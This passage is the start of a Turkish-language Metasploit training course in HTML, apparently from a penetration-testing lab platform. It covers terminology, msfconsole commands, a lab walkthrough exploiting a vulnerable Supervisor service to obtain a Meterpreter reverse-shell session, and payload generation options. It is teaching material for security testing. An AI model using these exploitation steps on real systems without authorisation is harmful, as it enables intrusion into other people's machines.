@@ -1,0 +1,524 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Metasploit ile Framework Kullanımı</title>
+    <link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+    <nav id="menu"></nav>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 1 / 11</div><h1>Giriş</h1></header><div class="training-markdown"><p>2003 yılında HD Moore tarafından başlatılan Metasploit, kısa sürede güvenlik topluluğu tarafından benimsenerek, hızla gelişti. Başlangıçta birkaç uzmana yönelik bir araç iken, zamanla etik hackerlar, güvenlik araştırmacıları ve bilgi güvenliği profesyonelleri arasında vazgeçilmez bir kaynak haline geldi. 2009 yılında Rapid7 tarafından satın alınmasıyla daha da profesyonel hale geldi.</p>
+<p>Metasploit, iki üründen oluşur: <strong>Metasploit Framework</strong> ve <strong>Metasploit Pro</strong>. Her iki versiyon da güçlü araçlar sunar.</p>
+<h2 id="baslik-1" tabindex="-1">Metasploit Pro</h2>
+<p>Metasploit Pro, daha çok web arayüzü üzerinden penetrasyon testi yapmayı tercih eden kullanıcılar için idealdir ancak ücretlidir. Pro versiyonu, Framework sürümünde bulunmayan birçok özelliği barındırır:</p>
+<ul>
+<li><strong>Görev Zincirleri:</strong> Otomatikleştirilmiş görevler zinciri oluşturarak karmaşık test senaryolarını basitleştirir.</li>
+<li><strong>Sosyal Mühendislik Araçları:</strong> Phishing saldırıları gibi sosyal mühendislik tekniklerini kolaylıkla uygulamanızı sağlar.</li>
+<li><strong>Güvenlik Açığı Doğrulama:</strong> Bulunan güvenlik açıklarının hızlı bir şekilde doğrulanmasına olanak tanır.</li>
+<li><strong>Grafiksel Kullanıcı Arayüzü (GUI):</strong> Kullanıcı dostu bir arayüzle çalışmayı kolaylaştırır.</li>
+<li><strong>Hızlı Başlangıç Sihirbazları:</strong> Yeni başlayanların hızla yön bulmasına yardımcı olur.</li>
+<li><strong>Nexpose ile Entegrasyon:</strong> Güvenlik açıklarının tespiti ve yönetimi için Nexpose ile entegrasyon sunar.</li>
+</ul>
+<p>Metasploit Pro, aynı zamanda komut satırı kullanıcıları için de özel bir konsol içerir. Bu konsol, msfconsole'a benzer bir deneyimle Pro'nun özelliklerine erişim sağlar ve komut satırını tercih eden gelişmiş kullanıcılar için idealdir.</p>
+<h3 id="baslik-2" tabindex="-1">Metasploit Pro'nun Gelişmiş Özellikleri</h3>
+<p>Metasploit Pro, gerçek dünya saldırılarını simüle etmek, veri toplamak ve bulunan açıkların giderilmesine yardımcı olacak penetrasyon testi özellikleri sunar:</p>
+<ul>
+<li><strong>Manuel Sömürü ve AV/IPS Kaçınma:</strong> Gelişmiş sömürü teknikleri ve güvenlik önlemlerini aşma.</li>
+<li><strong>Post-Exploration Modülleri ve Oturum Temizleme:</strong> Hedef sistemdeki erişim sonrası aşamaları yönetme.</li>
+<li><strong>Kimlik Bilgisi Yeniden Kullanımı ve Sosyal Mühendislik:</strong> Etkili kimlik avı kampanyaları düzenleme.</li>
+<li><strong>Hızlı Penetrasyon Testleri ve VPN Pivoting:</strong> Hızlı ve etkili testler için araçlar.</li>
+<li><strong>Veri Toplama ve İşaretleme:</strong> Toplanan verileri düzenleme ve raporlama.</li>
+</ul>
+<h3 id="baslik-3" tabindex="-1">Arayüz Seçenekleri</h3>
+<p>Metasploit Pro, hem web arayüzü hem de komut satırı arayüzü sunar. Web arayüzü, <a href="https://localhost:3790" target="_blank" rel="noopener noreferrer">https://localhost:3790</a> adresi üzerinden erişilebilir ve kullanımı kolay bir platform sağlar. Pro Console ise, komut satırı üzerinden Metasploit Pro ile etkileşim kurmanıza olanak tanır ve Framework konsoluyla benzer özelliklere sahiptir.</p>
+<h2 id="baslik-4" tabindex="-1">Metasploit Framework</h2>
+<p>Metasploit Framework, siber güvenlik alanında kullanılan en güçlü ve esnek araçlardan biridir. Açık kaynaklı bir proje olarak, güvenlik açıklarını keşfetmek, test etmek ve bu açıklar üzerinden saldırı senaryoları geliştirmek için kapsamlı bir platform sunar. Bilgi güvenliği uzmanları, etik hackerlar ve güvenlik araştırmacıları tarafından yaygın olarak kullanılan Metasploit, bir sistemdeki zafiyetleri değerlendirmek ve bunlara karşı savunma mekanizmaları geliştirmek için değerli bir kaynaktır. Kullanıcı dostu arayüzü, geniş modül ve exploit veritabanı ile Metasploit, karmaşık güvenlik testlerini basit ve erişilebilir hale getirir.</p>
+<p>Bu eğitimde, açık kaynaklı olan ve siber güvenlik camiasında geniş bir kullanıcı tabanına sahip Metasploit Framework üzerinde duracağız. Metasploit Framework, penetrasyon testleri ve kapsamlı güvenlik denetimleri gerçekleştirmek için gerekli altyapıyı, içeriği ve araçları sağlar.</p>
+<h2 id="baslik-5" tabindex="-1">Temel Terminoloji ve Bileşenler</h2>
+<p>Metasploit Framework'ü anlamak için, bazı temel terminolojileri ve bileşenlerini bilmek gerekir.</p>
+<p><strong>Modül:</strong> Çeşitli görevleri yerine getirmek üzere tasarlanmış bağımsız bileşenler. Exploitler, auxiliary modülleri, post-exploitation modülleri ve payloadlar bu kategoriye girer.</p>
+<p><strong>Exploit:</strong> Bir güvenlik açığından yararlanan ve saldırgana hedef sisteme erişim sağlayan bir programdır. Exploit genellikle bir payload taşır ve bu payloadı hedefe sistemde çalıştırır.</p>
+<p><strong>Payload:</strong> Bir exploitin başarılı olması durumunda hedef sistemde çalıştırılmak üzere tasarlanmış kod. Payloadlar, sistem üzerinde yetki elde etmek, veri çalmak veya sistem davranışını değiştirmek için kullanılabilir.</p>
+<p><strong>Auxiliary:</strong> Destekleyici modüller; zafiyet taraması, servis reddi saldırıları gibi direkt olmayan saldırı görevlerini yerine getirirler.</p>
+<p><strong>Shellcode:</strong> Hedef sistemde rastgele komutlar çalıştırmak için kullanılan bir payload türü.</p>
+<p><strong>Meterpreter:</strong> Etkileşimli bir kabuk sağlayan ileri düzey çok fonksiyonlu bir payload'dır. Meterpreter kabuğundan dosya indirebilir, kullanıcı hesapları için parola hash'lerini alabilir ve diğer ağlara geçiş yapabilirsiniz. Meterpreter, RAM'de çalıştığı için çoğu sızma tespit sistemleri tarafından tespit edilemez.</p>
+<p><strong>Bind Shell Payload:</strong> Sömürülen sistemde bir dinleyici başlatır ve saldırgan makinenin bu dinleyiciye bağlanmasını bekleyen shell türüdür.</p>
+<p><strong>Reverse Shell Payload:</strong> Saldırgan makineye bir komut istemi olarak geri bağlanır.</p>
+<p>Metasploit Framework'ün anlamı ve kullanımı, bu temel kavramlar ve bileşenlerle başlar. Her biri, platformun güçlü ve esnek bir araç olmasını sağlayan önemli bir parçadır. Metasploit'in sağladığı imkanları tam olarak anlamak ve etkili bir şekilde kullanmak için, bu terminolojilerle ve bileşenlerle aşina olmak önemlidir.</p></div>
+</article>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 2 / 11</div><h1>MSFConsole</h1></header><div class="training-markdown"><p>MSFConsole, Metasploit Framework'e erişim ve bu çerçevede çalışma imkanı sunan bir komut satırı arayüzüdür. Metasploit Framework'ü kullanırken genellikle MSFconsole tercih edilir. Bu arayüz, hedef tarama, güvenlik açıklarını kullanma ve veri toplama gibi işlemleri gerçekleştirmenize olanak tanır.</p>
+<h2 id="baslik-1" tabindex="-1">MSFConsole'u Başlatma</h2>
+<p>Linux'ta MSFConsole'u başlatmak için terminalde <code>msfconsole</code> komutunu çalıştıralım.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code><span class="tok-prompt">root💀hackerbox:~# </span>msfconsole</code></pre></div>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="MSFConsole'u Başlatma: büyüt"><img decoding="async" class="loading-image is-shown" alt="MSFConsole'u Başlatma" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image1-28a9c227d.webp"></button></span></p>
+<p>MSFConsole her başlatıldığında yukarıdaki görselde de görüldüğü üzere farklı bannerlar gelir. MSFConsole'u bu şekilde bannersiz başlatmak için aşağıdaki komutu kullanabiliriz.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code><span class="tok-prompt">root💀hackerbox:~# </span>msfconsole <span class="tok-flag">-q</span></code></pre></div>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="MSFConsole'u Başlatma: büyüt"><img decoding="async" class="loading-image is-shown" alt="MSFConsole'u Başlatma" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image2-72453a3f3.webp"></button></span></p>
+<h2 id="baslik-2" tabindex="-1">MSFConsole'da Yardım Alma Komutları</h2>
+<ul>
+<li>
+<p>Geçerli mod için uygun komutların bir listesini görmek için <code>help</code> komutunu kullanabiliriz. Herhangi bir modül seçili değilken, ana moddayken, <code>help</code> komutu genel olarak kullanılabilir komutlar için yardımı menüsünü gösterir. Modül modundayken ise, o modüle ait komutlar ve seçenekler için yardım menüsü gösterilir.</p>
+</li>
+<li>
+<p>Bir modül hakkında detaylı bilgi almak için <code>info &lt;module_name&gt;</code> yazın.</p>
+</li>
+</ul>
+<h2 id="baslik-3" tabindex="-1">Temel Komutlar</h2>
+<h3 id="baslik-4" tabindex="-1">search</h3>
+<p>MSFConsole'da bir arama yapmak için <code>search</code> komutunu kullanırız.</p>
+<p><code>search [&lt;options&gt;] [&lt;keywords&gt;:&lt;value&gt;]</code></p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>-h, --help                      Yardım menüsü
+-I, --ignore                    Tek eşleşme arama ile aynı ada sahipse komutu yoksay
+-o, --output &lt;filename&gt;         Çıktıyı csv formatında bir dosyaya gönderme
+-S, --filter &lt;filter&gt;           Arama sonuçlarını filtrelemek için kullanılan regex şeması
+-s, --sort-ascending &lt;column&gt;   Arama sonuçlarını belirtilen sütuna göre artan sırada sıralar</code></pre></div>
+<p><strong>Örnek</strong>
+<span class="lesson-image"><button class="lesson-image-open" aria-label="search: büyüt"><img decoding="async" class="loading-image is-loading" alt="search" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image3-0cbf123e6.webp"></button></span></p>
+<h3 id="baslik-5" tabindex="-1">use</h3>
+<p>Bir modülü seçmek için kullanılır. Yaptığımız bir arama sonucundaki listeden bir modülü numarasını kullanarak seçebiliriz ya da bir modülün tam yolunu belirtiriz.</p>
+<p><code>use &lt;module-number&gt;</code></p>
+<p>ya da</p>
+<p><code>use &lt;module-path&gt;</code></p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="use: büyüt"><img decoding="async" class="loading-image is-loading" alt="use" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image4-3440277b1.webp"></button></span></p>
+<h3 id="baslik-6" tabindex="-1">info</h3>
+<p>Bir modül hakkında detaylı bilgi almak için kullanılır.</p>
+<p>Bir modül seçiliyken <code>info</code> komutu çalıştırabiliriz.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="info: büyüt"><img decoding="async" class="loading-image is-loading" alt="info" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image5-1bbbe06e0.webp"></button></span></p>
+<h3 id="baslik-7" tabindex="-1">options</h3>
+<p>Seçili olan bir modülün yapılandırmalarını görüntülemek için kullanılır.</p>
+<p>Seçilen exploiti çalıştırmak için <strong>Required</strong> sütununda <strong>yes</strong> yazan alanların doldurulması gerekir. Diğer seçenekler opsiyoneldir.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="options: büyüt"><img decoding="async" class="loading-image is-loading" alt="options" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image6-33754cd9a.webp"></button></span></p>
+<h3 id="baslik-8" tabindex="-1">show</h3>
+<p><code>show</code> komutu ile encoderlar, nops, exploitler, payloadlar, auxiliary modüller, post modüller, pluginler ve seçenekler(options) görüntülenebilir.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="show: büyüt"><img decoding="async" class="loading-image is-loading" alt="show" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image7-c9092f6ae.webp"></button></span></p>
+<h3 id="baslik-9" tabindex="-1">set ve get</h3>
+<p><code>set</code> komutu ile bir seçeneğin değerini değiştirmek için kullanılır.</p>
+<p><code>get</code> komutu bir seçeneğin değerini görüntülemek için kullanılır.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="set ve get: büyüt"><img decoding="async" class="loading-image is-loading" alt="set ve get" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image8-13a017d8c.webp"></button></span></p>
+<h3 id="baslik-10" tabindex="-1">unset</h3>
+<p>Bir seçeneğin değerini temizlemek için kullanılır.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="unset: büyüt"><img decoding="async" class="loading-image is-loading" alt="unset" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image9-cd46e0f57.webp"></button></span></p>
+<h3 id="baslik-11" tabindex="-1">advanced</h3>
+<p>O anda etkin olan modül için gelişmiş seçenekleri gösterir.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="advanced: büyüt"><img decoding="async" class="loading-image is-loading" alt="advanced" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image11-14c016b8e.webp"></button></span></p>
+<h3 id="baslik-12" tabindex="-1">history</h3>
+<p>Komut geçmişini gösterir.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="history: büyüt"><img decoding="async" class="loading-image is-loading" alt="history" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image10-808b30285.webp"></button></span></p>
+<h3 id="baslik-13" tabindex="-1">sessions</h3>
+<p>Aktif olan oturumları listeler.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="sessions: büyüt"><img decoding="async" class="loading-image is-loading" alt="sessions" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image12-878fd800a.webp"></button></span></p>
+<h3 id="baslik-14" tabindex="-1">back</h3>
+<p>Seçili modülden çıkmak için kullanılır.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="back: büyüt"><img decoding="async" class="loading-image is-loading" alt="back" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image13-dde5729cf.webp"></button></span></p></div>
+</article>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 3 / 11</div><h1>Auxiliary</h1></header><div class="training-markdown"><p>Yardımcı modüller (auxiliary), hedefi istismar etmez ancak aşağıdaki gibi faydalı işlemler gerçekleştirebilir:</p>
+<ul>
+<li><strong>Yönetim:</strong> Hedef makinede değişiklik yapma, işletme veya manipülasyon.</li>
+<li><strong>Analiz:</strong> Çoğunlukla şifre kırma gibi analiz işlemleri gerçekleştiren araçlar.</li>
+<li><strong>Veri Toplama:</strong> Tek bir hedeften veri toplama, derleme veya sıralama.</li>
+<li><strong>Hizmet Reddi:</strong> Bir hedef makineyi veya servisi çökertme veya yavaşlatma.</li>
+<li><strong>Tarama:</strong> Hedefleri bilinen zafiyetler açısından tarama.</li>
+<li><strong>Sunucu Desteği:</strong> SMB, FTP gibi yaygın protokoller için sunucular çalıştırma.</li>
+</ul>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Ders görseli: büyüt"><img decoding="async" class="loading-image is-shown" alt="Ders görseli" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image14-80aeb8517.webp"></button></span></p>
+<h3 id="baslik-1" tabindex="-1">Web Scraping Uygulaması</h3>
+<p>MSFConsole'daki <code>auxiliary/scanner/http/scraper</code> modülünü kullanarak hedef sistemde, 80 portunda çalışan bir web sayfasındaki <code>&lt;title&gt;&lt;/title&gt;</code> etiketleri arasında yazanları bulalım.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Web Scraping Uygulaması: büyüt"><img decoding="async" class="loading-image is-shown" alt="Web Scraping Uygulaması" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image15-5baade7ae.webp"></button></span></p>
+<p><strong>HTTPS protokolü kullanan bir websitesinde web scraping uygulaması:</strong></p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Web Scraping Uygulaması: büyüt"><img decoding="async" class="loading-image is-shown" alt="Web Scraping Uygulaması" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image16-da6866901.webp"></button></span></p></div>
+</article>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 4 / 11</div><h1>Exploits</h1></header><div class="training-markdown"><p>Exploit modülü, zafiyetleri test etmek ve sistemlerdeki zafiyetleri istismar etmek için gerekli kodları içeren modüllerdir. Exploit modülleri, zafiyet içeren bir hedefe gereksinim duyar.</p>
+<p>Exploit modüllerini kullanmak için zafiyetli <code>Supervisor 3.3.2</code> servisi çalışan bir sistemi hedefimiz olarak kullanalım.</p>
+<p>MSFConsole'da aşağıdaki gibi arama yapalım.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>search type:exploit supervisor</code></pre></div>
+<p>Çıkan sonuçlar arasındaki <code>exploit/linux/http/supervisor_xmlrpc_exec</code> modülünü <code>use</code>komutuyla kullanalım.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Ders görseli: büyüt"><img decoding="async" class="loading-image is-shown" alt="Ders görseli" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image17-afdaa44a7.webp"></button></span></p>
+<p>Bir exploit modülünü seçtikten sonra otomatik olarak bir <code>payload</code> yapılandırılır. Otomatik olarak yapılandırılan bu payloadı daha sonra değiştirebiliriz.</p>
+<p>Exploit modülleri genellikle aşağıdaki seçeneklerin yapılandırılmasını gerektirir.</p>
+<ul>
+<li><strong>RHOST:</strong> Uzak hedefin IP adresi.</li>
+<li><strong>LHOST:</strong> Dinleme makinesinin IP adresi. Genellikle kendi bilgisayarımızın IP adresiyle yapılandırırız.</li>
+<li><strong>PAYLOAD:</strong> Bir exploit başarılı bir şekilde çalıştırıldıktan sonra çalıştırılacak kod. Örneğin sistemde bir kullanıcı oluşturmak, meterpreter oturumu açmak ya da shell almak olabilir.</li>
+</ul>
+<p><code>options</code> komutunu kullanarak payload yapılandırmaları dahil gerekli tüm ayarları görüntüleyebiliriz.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Ders görseli: büyüt"><img decoding="async" class="loading-image is-shown" alt="Ders görseli" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image18-059d6c37e.webp"></button></span></p>
+<h3 id="baslik-1" tabindex="-1">Exploit Ayarları</h3>
+<ul>
+<li><strong>RHOSTS:</strong> Hedef makinenin IP adresini belirtmemiz gerekiyor.</li>
+<li><strong>RPORT:</strong> Hedef makinenin port numarası, çalışan zafiyetli servis için otomatik olarak yapılandırılmış. Bu değeri değiştirmemize gerek yok.</li>
+<li><strong>TARGETURI:</strong> Hedef makinede çalışan servisin end-point yolu otomatik olarak yapılandırılmış. Bu değeri değiştirmemize gerek yok.</li>
+</ul>
+<h3 id="baslik-2" tabindex="-1">Payload Ayarları</h3>
+<p>Exploiti seçtiğimizde otomatik olarak <code>linux/x64/meterpreter/reverse_tcp</code> payloadı yapılandırılmıştı. Bu payload 64 bit linux sistemde meterpreter session ı açmak için tcp protokolü üzerinden reverse shell yöntemini kullanıyor.</p>
+<ul>
+<li><strong>LHOSTS:</strong> Dinleme makinesinin IP adresini belirtmemiz gerekiyor.</li>
+<li><strong>LPORT:</strong> Dinleme makinesinin port numarası belirtilir. Otomatik olarak 4444 değeri ile yapılandırılmış. Bu değeri değiştirmemize gerek yok.</li>
+</ul>
+<h3 id="baslik-3" tabindex="-1">Exploit Hedefi</h3>
+<p>Exploit hedeflerine baktığımızda Supervisor servisinin <code>3.0a1-3.3.2</code> versiyonlarında bu exploitin çalıştığını görüyoruz.</p>
+<h3 id="baslik-4" tabindex="-1">Gerekli Ayarların Yapılandırılması</h3>
+<p>Hedef makine adresini ve dinleme adresini ayarlayalım.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Gerekli Ayarların Yapılandırılması: büyüt"><img decoding="async" class="loading-image is-loading" alt="Gerekli Ayarların Yapılandırılması" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image19-ea0fdb1f3.webp"></button></span></p>
+<h3 id="baslik-5" tabindex="-1">Exploit Etme</h3>
+<p>Gerekli ayarları yaptıktan sonra <code>check</code> komutu ile exploiti çalıştırmadan çalışacak mı bunu kontrol edebiliriz. Bu <code>check</code> komutunu her exploit desteklememektedir ancak şu an seçmiş olduğumuz exploit <code>check</code> komutunu destekliyor.</p>
+<p><code>check</code> komutunu çalıştırdığımızda hedefin istismar edilebilir olduğu sonucunu gördük. Ardından <code>exploit</code> ya da <code>run</code> komutunu kullanarak exploiti çalıştırabiliriz.</p>
+<p><code>exploit</code> komutunu çalıştırdık ve <code>meterpreter</code> oturumu almayı başardık.</p>
+<p><span class="lesson-image"><button class="lesson-image-open" aria-label="Exploit Etme: büyüt"><img decoding="async" class="loading-image is-loading" alt="Exploit Etme" loading="lazy" src="https://storage.hackviser.com/file/hackviser-prod/trainings/sections/images/12f1e503-f9cf-4ef8-9453-59b4b1f03445/image20-b19c2a570.webp"></button></span></p></div>
+</article>
+
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 5 / 11</div><h1>Payloadlar</h1></header><div class="training-markdown"><p>Exploit modüllerinde, payload modülleri, bir exploit başarıya ulaştığında çalıştırılan shellcode'lardır. Genellikle bir meterpreter oturumu oluşturur, ancak bunun yerine kullanıcı hesapları eklemek veya zafiyetli bir hedefe karşı kodun başarılı bir şekilde çalıştırıldığını doğrulayan basit bir geri arama komutu çalıştırmak gibi işlemler de yapabilir.</p>
+<p>Payload modülleri, ayrıca bağımsız yürütülebilir dosyalar veya exploitler içinde kullanılmak üzere shellcode üretmek için tek başlarına da kullanılabilir.</p>
+<p>Payload modülleri, <code>modules/payloads/{singles,stages,stagers}/&lt;platform&gt;</code> klasöründe saklanır. MSFConsole başlatıldığında, stage'ler stager'ler ile birleştirilerek exploitlerde kullanabileceğiniz tam bir payload oluşturur. Daha sonra, handler'lar payloadlarla eşleştirilir, böylece MSFConsole, belirli bir iletişim mekanizmasıyla oturumlar oluşturmayı kontrol edebilir.</p>
+<p>Payloadlara, aşağıdaki gibi tüm parçaları belirten referans isimler verilir:</p>
+<ul>
+<li><strong>Aşamalı payloadlar (Staged payloads):</strong> <code>&lt;platform&gt;/[arch]/&lt;stage&gt;/&lt;stager&gt;</code></li>
+<li><strong>Tekil payloadlar (Single payload):</strong> /[arch]/</li>
+</ul>
+<p>Örneğin <strong>windows/x64/meterpreter/reverse_tcp</strong> payloadı; platform <code>windows</code>, mimari <code>x64</code>, iletilen son stage <code>meterpreter</code> ve bunu ileten stager <code>reverse_tcp</code>'dir.</p>
+<p>Mimari bazen gerekli olmayabilir veya varsayılan olması nedeniyle opsiyonel olabilir. Örneğin, <strong>php/meterpreter reverse_tcp</strong> için mimari gereksizdir.</p>
+<h3 id="baslik-1" tabindex="-1">Tekiller (Singles)</h3>
+<p>Tekli payloadlar, kendi kendine yeten ve tamamen bağımsız olarak çalışan payloadlardır. Tekli bir payload, hedef sisteme bir kullanıcı eklemek veya calc.exe dosyasını çalıştırmak kadar basit bir şey olabilir.</p>
+<p>Bu tür payloadlar bağımsızdır, bu nedenle netcat gibi metasploit dışı araçlarla da kullanılabilirler.</p>
+<h3 id="baslik-2" tabindex="-1">Stagers</h3>
+<p>Stager'lar saldırgan ve hedef arasında bir ağ bağlantısı kuran ve küçük ve güvenilir olacak şekilde, yürütümü bir sonraki aşamaya geçirmek için tasarlanmış bir ara programdır. Stager'lar, daha büyük ve daha fazla işlevselliğe sahip bir payload yüklemek için başlangıçta küçük bir payload kullanmamızı sağlar.</p>
+<h3 id="baslik-3" tabindex="-1">Aşamalar (Stages)</h3>
+<p>Aşamalar, stagers modülleri tarafından indirilen payload bileşenleridir. Çeşitli payload aşamaları meterpreter ve VNC Injection gibi boyut sınırı olmayan gelişmiş özellikler sağlar.</p>
+<h2 id="baslik-4" tabindex="-1">Payload Listeleme</h2>
+<p>MSFConsole'daki mevcut payloadları listelemek için <code>show payloads</code> komutunu çalıştırabiliriz.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msf6 &gt; show payloads
+&lt;SNIP&gt;
+<span class="tok-num">1458</span>  payload/windows/x64/vncinject/reverse_http                                                  normal  No     Windows x64 VNC Server (Reflective Injection), Windows x64 Reverse HTTP Stager (wininet)
+<span class="tok-num">1459</span>  payload/windows/x64/vncinject/reverse_https                                                 normal  No     Windows x64 VNC Server (Reflective Injection), Windows x64 Reverse HTTP Stager (wininet)
+<span class="tok-num">1460</span>  payload/windows/x64/vncinject/reverse_tcp                                                   normal  No     Windows x64 VNC Server (Reflective Injection), Windows x64 Reverse TCP Stager
+<span class="tok-num">1461</span>  payload/windows/x64/vncinject/reverse_tcp_rc4                                               normal  No     Windows x64 VNC Server (Reflective Injection), Reverse TCP Stager (RC4 Stage Encryption, Metasm)
+<span class="tok-num">1462</span>  payload/windows/x64/vncinject/reverse_tcp_uuid                                              normal  No     Windows x64 VNC Server (Reflective Injection), Reverse TCP Stager with UUID Support (Windows x64)
+<span class="tok-num">1463</span>  payload/windows/x64/vncinject/reverse_winhttp                                               normal  No     Windows x64 VNC Server (Reflective Injection), Windows x64 Reverse HTTP Stager (winhttp)
+<span class="tok-num">1464</span>  payload/windows/x64/vncinject/reverse_winhttps                                              normal  No     Windows x64 VNC Server (Reflective Injection), Windows x64 Reverse HTTPS Stager (winhttp)</code></pre></div>
+<h2 id="baslik-5" tabindex="-1">Payload Oluşturma</h2>
+<p>Exploit geliştirme sırasında, exploitinizde kullanmak üzere shellcode üretmeniz gerekir. Metasploit'te, payloadlar msfconsole içerisinden üretilebilir. Belirli bir payload seçiliyken <code>generate</code>, <code>pry</code>, ve <code>reload</code>  gibi komutları kullanabiliriz.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msf6 &gt; use payload/linux/x64/shell_bind_tcp
+msf6 payload(linux/x64/shell_bind_tcp) &gt; help
+&lt;SNIP&gt;
+
+Payload Commands
+================
+
+    Command           Description
+    -------           -----------
+    check             Check to see if a target is vulnerable
+    exploit           Creates a handler with the specified payload
+    generate          Generates a payload
+    reload            Reload the current module from disk
+    to_handler        Creates a handler with the specified payload
+
+&lt;SNIP&gt;</code></pre></div>
+<p>Şimdi <code>generate</code> komutunu <code>-h</code> parametresi ile çalıştırarak seçeneklerine bakalım.</p>
+<div class="lesson-code"><div><span class="lesson-code-dots" aria-hidden="true"><i></i><i></i><i></i></span></div><pre><code>msf6 payload(linux/x64/shell_bind_tcp) &gt; generate -h
+Usage: generate [options]
+
+Generates a payload. Datastore options may be supplied after normal options.
+
+Example: generate -f python LHOST=<span class="tok-num">127.0.0.1</span>
+
+OPTIONS:
+
+    -b   The list of characters to avoid example: '\x00\xff'
+    -E   Force encoding
+    -e   The encoder to use
+    -f   Output format: base32,base64,bash,c,csharp,dw,dword,go,golang,hex,java,js_be,js_le,masm,nim,nimlang,num,octal,perl,pl,powershell,ps1,py,python,raw,rb,ruby,rust,rustlang,sh,vbapplication,vbscript,asp,aspx,aspx-exe,axis2,dll,ducky-script-psh,elf,elf-so,exe,exe-only,exe-service,exe-small,hta-psh,jar,jsp,loop-vbs,macho,msi,msi-nouac,osx-app,psh,psh-cmd,psh-net,psh-reflection,python-reflection,vba,vba-exe,vba-psh,vbs,war
+    -h   Show this message
+    -i   The number of times to encode the payload
+    -k   Preserve the template behavior and inject the payload as a new thread
+    -n   Prepend a nopsled of [length] size on to the payload
+    -o   The output file name (otherwise stdout)
+    -O   Deprecated: alias for the '-o' option
+    -p   The platform of the payload
+    -P   Total desired payload size, auto-produce appropriate NOP sled length
+    -S   The new section name to use when generating (large) Windows binaries
+    -v   Verbose output (display stage in addition to stager)
+    -x   Specify a custom executable file to use as a template</code></pre></div>
+<p>Shellcode üretmek için aşağıdaki gibi <code>generate</code> komutunu çalıştırabiliriz.</p>
